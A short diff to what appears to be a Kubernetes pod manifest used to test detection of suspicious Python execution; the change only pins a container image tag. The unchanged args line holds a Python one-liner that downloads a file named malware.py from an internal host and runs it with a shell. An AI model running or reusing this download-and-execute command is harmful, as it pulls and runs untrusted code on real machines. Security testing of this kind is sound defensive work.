@@ -6,7 +6,7 @@ spec:
   restartPolicy: Never
   containers:
   - name: python-executed-with-suspicious-arguments
-    image: angelrita/base-ubuntu:latest
+    image: angelrita/base-ubuntu:1.0.0
     #imagePullPolicy: Never
     command: ['sh']
     args: ["-c", "python3 -c 'import urllib.request,subprocess; open(\"/tmp/malware.py\",\"wb\").write(urllib.request.urlopen(\"http://10.113.107.226:8000/malware.py\").read()); subprocess.call(\"python3 /tmp/malware.py\",shell=True)'"]
